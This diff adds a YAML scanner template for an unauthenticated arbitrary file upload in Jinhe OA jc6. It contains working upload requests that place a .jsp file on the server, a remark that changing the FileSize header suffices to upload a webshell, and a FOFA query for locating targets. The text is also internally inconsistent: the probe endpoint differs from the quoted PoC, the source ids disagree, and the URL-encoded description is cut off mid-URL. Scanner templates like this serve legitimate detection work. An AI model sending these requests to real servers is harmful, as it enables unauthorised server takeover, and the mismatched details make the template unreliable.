@@ -1,0 +1,130 @@
+Id:
+VulnIde: 'vuln-Tss-6916'
+Name: 'J1-15金和-OA-文件上传'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/jc6/JHSoft.WCF/Attachment/UploadFile'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10.15; rv:109.0) Gecko/20100101 Firefox/115.0
+      Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7
+      UploadFileName: 2.jsp
+      FileSize: 40
+      StartPosition: 0
+    PostData: |-
+      <% out.println("Hello, World!"); %>
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      upload success
+      上传成功
+      save path
+      文件上传成功
+      shell.jpg
+      /scripts/
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-434'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】J1-15金和-OA-文件上传
+  
+  【复现要点（语料节选）】
+  %3Ch1%3EJ1-15金和-OA-文件上传%3C/h1%3E
+  %3Ch3%3E漏洞描述：%3C/h3%3E
+  %3Cp%3E金和OA jc6系统uploadFileForJinht接口处存在任意文件上传漏洞，未经身份认证的攻击者可利用此漏洞上传恶意后门文件，最终可导致服务器失陷。%3C/p%3E
+  %3Ch3%3E影响版本：%3C/h3%3E
+  %3Cul%3E
+  %3Cli%3E金和 OA%3C/li%3E
+  %3C/ul%3E
+  %3Ch3%3E网络测绘:%3C/h3%3E
+  %3Ch3%3E# fofa语法：%3C/h3%3E
+  %3Cp%3EFOFA：app="金和网络-金和OA"%3C!-- raw HTML omitted --%3E%3Cimg src="/ueditor/php/upload/image/20240910/1725971366300987.png" alt="image"%3E%3C/p%3E
+  %3Ch3%3E漏洞复现:%3C/h3%3E
+  %3Cp%3Epayload：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EPOST /jc6/JHSoft.WCF/Attachment/uploadFileForJinht HTTP/1.1
+  Host: your-ip
+  User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10.15; rv:109.0) Gecko/20100101 Firefox/115.0
+  Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7
+  Accept-Encoding: gzip, deflate
+  Accept-Language: zh-CN,zh;q=0.9,en;q=0.8
+  Connection: close
+  UploadFileName: 1.jsp
+  FileSize: 40
+  StartPosition: 0
+  isFromMobilePhone: 1
+  <% out.println("Hello, World!"); %>
+  %3C/pre%3E
+  %3Cp%3E效果图:%3C!-- raw HTML omitted --%3EPS：上传webshell需要修改请求头 FileSize长度%3C!-- raw HTML omitted --%3E%3Cimg src="/ueditor/php/upload/image/20240910/17259713674547
+  
+  【判定依据】上传请求返回成功特征即判定（后续需人工确认落盘路径）。
+  【语料来源】xsssql（xsssql/aid-17078）
+Solution: |-
+  上传文件重命名并隔离存储，校验类型/内容白名单，上传目录禁止执行权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=117078
+  https://poc.xsssql.com/ueditor/php/upload/image/20240910/1725971366300987.png
+  https://poc.xsssql.com/ueditor/php/upload/image/20240910/1725971367454759.png
+  https://poc.xsssql.com/ueditor/php/upload/image/20240910/1725971367894255.png
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: J1-15金和-OA-文件上传
+    Description: |
+      【语料描述】J1-15金和-OA-文件上传
+      
+      【复现要点（语料节选）】
+      %3Ch1%3EJ1-15金和-OA-文件上传%3C/h1%3E
+      %3Ch3%3E漏洞描述：%3C/h3%3E
+      %3Cp%3E金和OA jc6系统uploadFileForJinht接口处存在任意文件上传漏洞，未经身份认证的攻击者可利用此漏洞上传恶意后门文件，最终可导致服务器失陷。%3C/p%3E
+      %3Ch3%3E影响版本：%3C/h3%3E
+      %3Cul%3E
+      %3Cli%3E金和 OA%3C/li%3E
+      %3C/ul%3E
+      %3Ch3%3E网络测绘:%3C/h3%3E
+      %3Ch3%3E# fofa语法：%3C/h3%3E
+      %3Cp%3EFOFA：app="金和网络-金和OA"%3C!-- raw HTML omitted --%3E%3Cimg src="/ueditor/php/upload/image/20240910/1725971366300987.png" alt="image"%3E%3C/p%3E
+      %3Ch3%3E漏洞复现:%3C/h3%3E
+      %3Cp%3Epayload：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EPOST /jc6/JHSoft.WCF/Attachment/uploadFileForJinht HTTP/1.1
+      Host: your-ip
+      User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10.15; rv:109.0) Gecko/20100101 Firefox/115.0
+      Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7
+      Accept-Encoding: gzip, deflate
+      Accept-Language: zh-CN,zh;q=0.9,en;q=0.8
+      Connection: close
+      UploadFileName: 1.jsp
+      FileSize: 40
+      StartPosition: 0
+      isFromMobilePhone: 1
+      <% out.println("Hello, World!"); %>
+      %3C/pre%3E
+      %3Cp%3E效果图:%3C!-- raw HTML omitted --%3EPS：上传webshell需要修改请求头 FileSize长度%3C!-- raw HTML omitted --%3E%3Cimg src="/ueditor/php/upload/image/20240910/17259713674547
+      
+      【判定依据】上传请求返回成功特征即判定（后续需人工确认落盘路径）。
+      【语料来源】xsssql（xsssql/aid-17078）
+    Solution: |
+      上传文件重命名并隔离存储，校验类型/内容白名单，上传目录禁止执行权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Arbitrary File Upload (xsssql aid-17078)
+    Description: |
+      [Corpus] Arbitrary File Upload in the component described by the article (aid-17078). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Rename and isolate uploaded files, validate type/content against an allowlist, and disable execution on upload directories.
+    AffectedProducts: ""
